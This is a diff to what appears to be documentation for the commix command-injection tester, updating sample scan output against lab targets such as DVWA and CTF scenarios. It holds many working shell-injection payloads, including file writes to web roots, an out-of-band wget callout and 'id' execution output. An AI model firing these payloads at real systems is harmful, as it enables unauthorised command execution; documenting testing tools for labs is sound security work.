@@ -108,23 +108,23 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 ```
 
 ```
-Identified the following injection point with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: LFH;echo ENKIAB$((71+51))$(echo ENKIAB)ENKIAB;
+ * Payload: 127.0.0.1;echo ENKIAB$((71+51))$(echo ENKIAB)ENKIAB;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: LFH;JVI="$(echo RBZHGX)";if [ ${#JVI} -eq 6 ];then echo LRBUBN;fi;
+ * Payload: 127.0.0.1;JVIR=$(echo RBZHGX);if [ ${#JVIR} -eq 6 ];then echo LRBUBN;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: LFH;JVI=$(echo YNUHNR);JVI1=${#JVI};sleep $((5*(6==$JVI1)));
+ * Payload: 127.0.0.1;JVIR=$(echo YNUHNR);JVIR1=${#JVIR};sleep $((5*(6==$JVIR1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: LFH;echo BCYBIS >/var/www/html/BCYBIS.txt;
+ * Payload: 127.0.0.1;echo BCYBIS >/var/www/html/BCYBIS.txt;
 [23:12:18] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell type: 'POSIX'
@@ -146,23 +146,23 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 ```
 
 ```
-Identified the following injection point with a total of 68 HTTP(S) requests:
+Identified the following injection point(s) with a total of 68 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: JBT&echo STMCMV$((29+26))$(echo STMCMV)STMCMV&
+ * Payload: 127.0.0.1&echo STMCMV$((29+26))$(echo STMCMV)STMCMV&
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: JBT\nHPF="$(echo HDIQHT)"\nif [ ${#HPF} -eq 6 ]\nthen echo UNPHZO\nfi\n
+ * Payload: 127.0.0.1\nHPFG=$(echo HDIQHT)\nif [ ${#HPFG} -eq 6 ]\nthen echo UNPHZO\nfi\n
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: JBT\nHPF=$(echo XYODIQ)\nHPF1=${#HPF}\nsleep $((5*(6==$HPF1)))\n
+ * Payload: 127.0.0.1\nHPFG=$(echo XYODIQ)\nHPFG1=${#HPFG}\nsleep $((5*(6==$HPFG1)))\n
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: JBT\necho CLXSYI >/var/www/html/CLXSYI.txt\n
+ * Payload: 127.0.0.1\necho CLXSYI >/var/www/html/CLXSYI.txt\n
 [23:13:09] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell type: 'POSIX'
@@ -191,11 +191,11 @@ python commix.py --url="http://dvwa/vulnerabilities/exec/" \
 [23:13:56] [warning] Heuristic (basic) test shows that POST parameter 'ip' might not be injectable.
 [23:13:57] [info] Attempting to create a file in directory '/var/www/html/' for execution output.
 POST parameter 'ip' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
-Identified the following injection point with a total of 117 HTTP(S) requests:
+Identified the following injection point(s) with a total of 117 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: File-based
  * Type: Blind command injection
- * Payload: ABB\necho CNDBTF >/var/www/html/CNDBTF.txt\n
+ * Payload: 127.0.0.1\necho CNDBTF >/var/www/html/CNDBTF.txt\n
 [23:13:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
 Command shell type: 'POSIX'
@@ -321,11 +321,11 @@ Parameter: addr (Cookie)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;NLZ="$(echo XIRYAB)";[ ${#NLZ} -eq 6 ];
+ * Payload: 127.0.0.1;NLZG=$(echo XIRYAB);[ ${#NLZG} -eq 6 ];
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;NLZ=$(echo QEWTAJ);NLZ1=${#NLZ};sleep $((5*(6==$NLZ1)));
+ * Payload: 127.0.0.1;NLZG=$(echo QEWTAJ);NLZG1=${#NLZG};sleep $((5*(6==$NLZG1)));
 
  * Technique: File-based
  * Type: Blind command injection
@@ -349,7 +349,7 @@ adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestri
 the parameter is injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 162 HTTP(S) requests:
+Identified the following injection point(s) with a total of 162 HTTP(S) requests:
 Parameter: user-agent (HTTP Header)
  * Technique: Results-based
  * Type: Classic command injection
@@ -357,11 +357,11 @@ Parameter: user-agent (HTTP Header)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: commix/v4.2.dev179 (https://commixproject.com)'\nMNR="$(echo WKLLRO)"\n[ ${#MNR} -eq 6 ]\n'
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)'\nMNRV=$(echo WKLLRO)\n[ ${#MNRV} -eq 6 ]\n'
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: commix/v4.2.dev179 (https://commixproject.com)';MNR=$(echo BJITZX);MNR1=${#MNR};sleep $((5*(6==$MNR1)));'
+ * Payload: commix/v4.2.dev179 (https://commixproject.com)';MNRV=$(echo BJITZX);MNRV1=${#MNRV};sleep $((5*(6==$MNRV1)));'
 
  * Technique: File-based
  * Type: Blind command injection
@@ -390,7 +390,7 @@ adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestri
 the parameter is injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 162 HTTP(S) requests:
+Identified the following injection point(s) with a total of 162 HTTP(S) requests:
 Parameter: referer (HTTP Header)
  * Technique: Results-based
  * Type: Classic command injection
@@ -398,11 +398,11 @@ Parameter: referer (HTTP Header)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: http://localhost:8081/scenarios/referer/referer(classic).php'\nJLR="$(echo IOKNTG)"\n[ ${#JLR} -eq 6 ]\n'
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php'\nJLRQ=$(echo IOKNTG)\n[ ${#JLRQ} -eq 6 ]\n'
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';JLR=$(echo XWBMRT);JLR1=${#JLR};sleep $((5*(6==$JLR1)));'
+ * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';JLRQ=$(echo XWBMRT);JLRQ1=${#JLRQ};sleep $((5*(6==$JLRQ1)));'
 
  * Technique: File-based
  * Type: Blind command injection
@@ -442,7 +442,7 @@ point; adding `--os-cmd="id"` to the command above confirms exploitation. Left u
 confirms the parameter is injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 55 HTTP(S) requests:
+Identified the following injection point(s) with a total of 55 HTTP(S) requests:
 Parameter: addr (POST)
  * Technique: Results-based
  * Type: Classic command injection
@@ -450,11 +450,11 @@ Parameter: addr (POST)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: ;HKO="$(echo REDWPX)";[ ${#HKO} -eq 6 ];
+ * Payload: ;HKOK=$(echo REDWPX);[ ${#HKOK} -eq 6 ];
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: ;HKO=$(echo RRFAHH);HKO1=${#HKO};sleep $((5*(6==$HKO1)));
+ * Payload: ;HKOK=$(echo RRFAHH);HKOK1=${#HKOK};sleep $((5*(6==$HKOK1)));
 
  * Technique: File-based
  * Type: Blind command injection
@@ -507,23 +507,23 @@ adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestri
 the parameter is injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (POST)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: PVZ;echo UPEHBS$((43+28))$(echo UPEHBS)UPEHBS;
+ * Payload: 127.0.0.1;echo UPEHBS$((43+28))$(echo UPEHBS)UPEHBS;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: PVZ;VHX="$(echo DEKHBS)";if [ ${#VHX} -eq 6 ];then echo MFUNZX;fi;
+ * Payload: 127.0.0.1;VHXI=$(echo DEKHBS);if [ ${#VHXI} -eq 6 ];then echo MFUNZX;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: PVZ;VHX=$(echo RVMKBG);VHX1=${#VHX};sleep $((5*(6==$VHX1)));
+ * Payload: 127.0.0.1;VHXI=$(echo RVMKBG);VHXI1=${#VHXI};sleep $((5*(6==$VHXI1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: PVZ;echo HOKDZW >/var/www/commix-testbed.com/public_html/HOKDZW.txt;
+ * Payload: 127.0.0.1;echo HOKDZW >/var/www/commix-testbed.com/public_html/HOKDZW.txt;
 [23:07:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
@@ -585,7 +585,7 @@ unrestricted, only results-based confirms - boolean/time/file-based all need `${
 brace block catches:
 
 ```text
-Identified the following injection point with a total of 7 HTTP(S) requests:
+Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 Parameter: output (POST)
  * Technique: Results-based
  * Type: Classic command injection
@@ -633,7 +633,7 @@ left unrestricted, only results-based confirms - exactly as expected, since it's
 whose payload needs neither `=` nor `-`:
 
 ```text
-Identified the following injection point with a total of 64 HTTP(S) requests:
+Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: cmd (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -686,7 +686,7 @@ of the challenge's `validateFile`/`IO.read` logic, the live Dojo target no longe
 automated testing):**
 
 ```text
-Identified the following injection point with a total of 151 HTTP(S) requests:
+Identified the following injection point(s) with a total of 151 HTTP(S) requests:
 Parameter: page (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -694,11 +694,11 @@ Parameter: page (GET)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: |\nISZ="$(echo JOSNGC)"\nif [ ${#ISZ} -eq 6 ]\nthen echo UDRZKJ\nfi\n\nx
+ * Payload: |\nISZI=$(echo JOSNGC)\nif [ ${#ISZI} -eq 6 ]\nthen echo UDRZKJ\nfi\n\nx
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: |\nISZ=$(echo EERRER)\nISZ1=${#ISZ}\nsleep $((5*(6==$ISZ1)))\n\nx
+ * Payload: |\nISZI=$(echo EERRER)\nISZI1=${#ISZI}\nsleep $((5*(6==$ISZI1)))\n\nx
 
  * Technique: File-based
  * Type: Blind command injection
@@ -757,7 +757,7 @@ Parameter: input (POST)
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: test＇&&OTO="$(echo YYATMB)"&&[ ${#OTO} -eq 6 ]&&:＇
+ * Payload: test＇&&OTOE=$(echo YYATMB)&&[ ${#OTOE} -eq 6 ]&&:＇
 
  * Technique: Time-based
  * Type: Blind command injection
@@ -765,7 +765,7 @@ Parameter: input (POST)
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: GOB＇&&echo QHIKLX >/var/www/html/QHIKLX.txt&&:＇
+ * Payload: test＇&&echo QHIKLX >/var/www/html/QHIKLX.txt&&:＇
 ```
 
 > [!NOTE]
@@ -793,11 +793,11 @@ python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" 
 [23:08:44] [info] Testing the out-of-band blind command injection technique, please wait...... (done)
 [23:08:58] [info] POST parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind command injection technique.
 POST parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
-Identified the following injection point with a total of 13 HTTP(S) requests:
+Identified the following injection point(s) with a total of 13 HTTP(S) requests:
 Parameter: addr (POST)
  * Technique: Out-of-band (HTTPS)
  * Type: Blind command injection
- * Payload: IUO;wget -qO- https://vb6iktbm81odwp375p582gwedfqhtegrs.oast.fun/VNHJEJ$((1704+7184))VNHJEJ;
+ * Payload: 127.0.0.1;wget -qO- https://vb6iktbm81odwp375p582gwedfqhtegrs.oast.fun/VNHJEJ$((1704+7184))VNHJEJ;
 [23:08:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
@@ -839,7 +839,7 @@ of the challenge's filter, the live Root-Me target sitting behind its own anti-a
 door):**
 
 ```text
-Identified the following injection point with a total of 85 HTTP(S) requests:
+Identified the following injection point(s) with a total of 85 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: Time-based
  * Type: Blind command injection
@@ -957,7 +957,7 @@ of the challenge's filter and dictionary, the live Natas target needing credenti
 before it):**
 
 ```text
-Identified the following injection point with a total of 8 HTTP(S) requests:
+Identified the following injection point(s) with a total of 8 HTTP(S) requests:
 Parameter: needle (GET)
  * Technique: File-based
  * Type: Blind command injection
@@ -1001,11 +1001,11 @@ python commix.py --url="http://commix-testbed/scenarios/ctf/dvwa_command_injecti
 of DVWA's own "high" security level filter):**
 
 ```text
-Identified the following injection point with a total of 94 HTTP(S) requests:
+Identified the following injection point(s) with a total of 94 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: File-based
  * Type: Blind command injection
- * Payload: KXQ|echo RSFMOZ >/var/www/html/RSFMOZ.txt|:
+ * Payload: 127.0.0.1|echo RSFMOZ >/var/www/html/RSFMOZ.txt|:
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
